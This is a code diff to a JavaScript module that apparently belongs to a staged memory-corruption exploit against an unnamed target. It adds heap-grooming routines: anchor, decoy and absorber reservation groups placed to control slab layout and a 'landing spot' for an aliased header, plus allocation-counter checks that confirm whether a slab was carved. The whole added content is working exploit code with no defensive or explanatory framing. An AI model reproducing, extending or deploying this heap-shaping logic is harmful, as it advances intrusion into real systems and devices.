@@ -1,6 +1,6 @@
 import coreRuntime, {waitMs} from "../runtime.mjs";
 import {log, verboseLog, isVerboseLogging} from "../logger.mjs";
-import {formatOpenFootprint, formatStepState, formatWarmupLine, formatWaveOutcome, formatWaveStateLine} from "../log-format.mjs";
+import {formatOpenFootprint, formatStepState, formatWarmupLine, formatWaveOutcome, formatWaveStateLine, heapCounterAt} from "../log-format.mjs";
 import {isPathSafeHeader, stepCount} from "../helpers/alias-header.mjs";
 import {openReservationGroupCycle} from "../helpers/group-trace.mjs";
 import {alignClassPageBursts, openClassPageBurst,
@@ -61,6 +61,117 @@ export async function openPrePinConditioning({config, pktBuf, rootSession}) {
     return {ok: true, skipped: false, groups, before, after};
 }
 
+// ----- Candidate geometry: anchor, absorber, candidate storage (S13) -----
+
+/**
+ * Open an anchor reservation group just before the candidate storage so its class-13 slab sits
+ * below the class-51 array the candidate allocates. Closing the group right after the candidate
+ * open returns a three-page block directly below the array: the free run the aim derives from,
+ * manufactured instead of inherited from the boot's heap layout.
+ */
+export async function openCandidateAnchor({pktBuf, rootSession}) {
+    const before = isVerboseLogging() ? readAllocationCounters(rootSession, pktBuf) : null;
+    const group = openReservationGroupCycle({pktBuf, rootSession});
+
+    if (group?.ok !== true) {
+        return {ok: false, error: group?.error || "anchor reservation group failed"};
+    }
+
+    if (isVerboseLogging()) {
+        const after = readAllocationCounters(rootSession, pktBuf);
+
+        await verboseLog("ANCHOR: 1 group(s) held before the candidate open" +
+            formatOpenFootprint(before, after));
+    }
+
+    return {ok: true, groups: [group]};
+}
+
+/** Release the anchor groups right after the candidate open. */
+export async function closeCandidateAnchor(groups, pktBuf) {
+    for (const group of groups || []) {
+        closeReservationGroup(group, true, pktBuf);
+    }
+
+    if (isVerboseLogging() && Array.isArray(groups) && groups.length) {
+        await verboseLog("ANCHOR: released " + groups.length + " group(s) after the candidate open");
+    }
+}
+
+/** Open the decoy reservation group held below the anchor by a stock rescue attempt. */
+export async function openAnchorDecoy({pktBuf, rootSession}) {
+    const group = openReservationGroupCycle({pktBuf, rootSession});
+
+    if (group?.ok !== true) {
+        return {ok: false, error: group?.error || "anchor decoy reservation group failed"};
+    }
+
+    if (isVerboseLogging()) {
+        await verboseLog("ANCHOR DECOY: 1 group(s) held before the anchor");
+    }
+
+    return {ok: true, group};
+}
+
+/** Release the decoy group right before the sixth content storage open. */
+export async function closeAnchorDecoy(group, pktBuf) {
+    if (!group) {
+        return;
+    }
+
+    closeReservationGroup(group, true, pktBuf);
+    await log("ANCHOR DECOY: released the group before the sixth content storage open; the class-55 slab carve takes its block, not the front.");
+}
+
+/** Close a decoy group that never reached the sixth open. */
+export function discardAnchorDecoy(group, pktBuf) {
+    if (!group) {
+        return;
+    }
+
+    closeReservationGroup(group, true, pktBuf);
+}
+
+/**
+ * Open one content storage inside the anchor window and prime its offset-0 block. The open
+ * consumes a class-51 chunk: it either takes the last stock chunk (the candidate then carves
+ * the slab above the anchor) or carves that slab itself and owns chunk 0, the landing spot.
+ */
+export async function openAliasAbsorber({helpers, pktBuf, rootSession}) {
+    const before = readAllocationCounters(rootSession, pktBuf);
+    const handle = openContentStorage(rootSession);
+
+    if (!handle) {
+        return {ok: false, handle: 0, primeHex: null, carved: false, error: "absorber-open-failed"};
+    }
+
+    const prime = helpers.primeStorageOffsetZero({storageHandle: handle});
+    const after = readAllocationCounters(rootSession, pktBuf);
+    const carved = didAbsorberCarve(before, after);
+
+    if (isVerboseLogging() && before && after) {
+        await verboseLog("OPEN: label=absorber" + formatOpenFootprint(before, after));
+    }
+
+    if (prime?.ok === true) {
+        if (isVerboseLogging()) {
+            await verboseLog("Absorber storage prime: bytes=" + prime.hex + ".");
+        }
+
+        return {ok: true, handle, primeHex: prime.hex, carved, error: null};
+    }
+
+    return {ok: false, handle, primeHex: null, carved, error: prime?.detail || "absorber-prime-failed"};
+}
+
+/** An open that carves the class-51 slab lowers c3; a stock-chunk open leaves it flat. */
+function didAbsorberCarve(before, after) {
+    const stateBefore = heapCounterAt(before, 3);
+    const stateAfter = heapCounterAt(after, 3);
+
+    return stateBefore !== null && stateAfter !== null && stateAfter < stateBefore;
+}
+
 // ----- Candidate storage and cache alias (S13 and S14) -----
 
 /**
@@ -82,6 +193,8 @@ export async function prepareCandidateStorage({
     let failureReason = null;
     let controlHex = "";
     let aliasControlHex = "";
+    let storagePrimeHex = null;
+    let storagePrimeCounters = null;
     let allocationCost = null;
     let openCounters = null;
     let readbackBaselines = null;
@@ -114,6 +227,31 @@ export async function prepareCandidateStorage({
             }
 
             candidateReady = false;
+        } else {
+            /*
+             * The alias read left the storage's bucket-0 descriptor on the ALIAS_OFFSET block,
+             * so read offset 0 once more to put the offset-0 block back and make the storage a
+             * witness for a header that landed in its array.
+             */
+            const tracePrime = isVerboseLogging();
+            const primeBefore = tracePrime ? readAllocationCounters(rootSession, pktBuf) : null;
+            const storagePrime = helpers.primeStorageOffsetZero({storageHandle});
+
+            if (storagePrime?.ok === true && storagePrime.hex === controlHex) {
+                storagePrimeHex = storagePrime.hex;
+            }
+
+            if (isVerboseLogging()) {
+                const primeAfter = readAllocationCounters(rootSession, pktBuf);
+
+                if (primeBefore || primeAfter) {
+                    storagePrimeCounters = {before: primeBefore, after: primeAfter};
+                }
+
+                await verboseLog("Storage prime: " +
+                    (storagePrimeHex ? "bytes=" + storagePrimeHex :
+                        "failed · detail=" + (storagePrime?.detail || "mismatch")) + ".");
+            }
         }
     }
 
@@ -204,7 +342,7 @@ export async function prepareCandidateStorage({
     }
 
     return {ok: true, candidateReady, candidateHandle, primeHex,
-        candidateReadPending: deferredPrimeRead, controlHex,
+        candidateReadPending: deferredPrimeRead, controlHex, storagePrimeHex, storagePrimeCounters,
         aliasControlHex, readbackBaselines, baselinesCounters, allocationCost, openCounters, failureReason};
 }
 
